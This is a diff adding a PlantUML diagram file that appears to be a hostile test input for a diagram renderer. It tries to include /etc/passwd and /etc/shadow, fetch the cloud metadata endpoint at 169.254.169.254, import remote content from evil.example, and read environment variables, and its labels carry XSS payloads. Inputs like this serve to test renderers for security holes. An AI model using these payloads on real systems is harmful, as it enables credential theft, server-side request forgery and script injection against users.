@@ -1,0 +1,15 @@
+@startuml
+!include /etc/passwd
+!includeurl http://169.254.169.254/latest/meta-data/
+!import evil.puml
+!theme spacelab from https://evil.example
+!$x = "%getenv('HOME')"
+!function $f()
+  !return %load_json("/etc/shadow")
+!endfunction
+participant "<script>alert(1)</script>" as A
+participant "[click me](javascript:alert(1))" as B
+A -> B : <img src=x onerror=alert(1)> | pipe | `tick`
+B -> A : [[https://evil.example link]] %getenv("PATH")
+note over A : <svg onload=alert(1)>
+@enduml
